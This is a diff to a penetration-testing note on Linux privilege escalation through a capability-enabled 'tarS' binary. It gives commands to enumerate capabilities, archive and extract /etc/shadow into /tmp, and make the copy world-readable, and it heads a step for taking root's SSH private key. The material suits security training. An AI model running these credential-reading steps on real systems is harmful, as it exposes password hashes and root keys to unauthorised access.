@@ -1,14 +1,14 @@
 ---
 description: >-
-  Capabilities (tarS) notes for Linux privilege escalation, with enumeration steps, exploitation examples, and reporting-focused validation.
+  Capabilities (tarS binary) notes for Linux privilege escalation, with enumeration steps, exploitation examples, and reporting-focused validation.
 icon: spinner
 ---
 
-# Capabilities (tarS) - Linux Privilege Escalation
+# Capabilities (tarS Binary) - Linux Privilege Escalation
 
 ## What It Is
 
-Linux capabilities split root privileges into granular rights that can be assigned to binaries. Dangerous capabilities such as `cap_setuid+ep`, `cap_dac_read_search+ep`, or file write capabilities can bypass normal user restrictions. This specific page focuses on **Capabilities (tarS)** and keeps the exploitation flow practical: identify the condition, validate it safely, then run the smallest payload needed to prove impact.
+Linux capabilities split root privileges into granular rights that can be assigned to binaries. Dangerous capabilities such as `cap_setuid+ep`, `cap_dac_read_search+ep`, or file write capabilities can bypass normal user restrictions. This specific page focuses on a capability-enabled **tarS** binary and keeps the exploitation flow practical: identify the condition, validate it safely, then run the smallest payload needed to prove impact.
 
 ## Enumeration
 
@@ -26,19 +26,19 @@ getcap -r / 2>/dev/null
 getcap -r / 2>/dev/null
 ```
 
-Use the `getcap` command to explore system capabilities. Identify an ability to list all documents in the system.
+Use `getcap` to enumerate file capabilities. Identify binaries that can read files outside the current user's normal permissions.
 
 <figure><img src="../../.gitbook/assets/image (1749).png" alt=""><figcaption></figcaption></figure>
 
-** Capture /etc/shadow file with tar**
+**Capture `/etc/shadow` with tarS**
 
-Create a folder in the /tmp directory and include the /etc/shadow file with the following command:
+Create an archive containing `/etc/shadow`:
 
 ```bash
 tarS -cvf shadow.tar /etc/shadow
 ```
 
-Uncompress the archive in the /tmp directory. As a creator, modify the rights to view the contents of /etc/shadow.
+Extract the archive in `/tmp`, then relax permissions on the copied file so it can be read:
 
 ```bash
 tar -xvf /tmp/shadow.tar -C /tmp/
@@ -47,7 +47,7 @@ chmod 644 /tmp/etc/shadow
 
 <figure><img src="../../.gitbook/assets/image (1750).png" alt=""><figcaption></figcaption></figure>
 
-**Capture of private key .ssh with tar**
+**Capture the root SSH private key with tarS**
 
 Capture the .ssh private key of the root user with the following command:
 
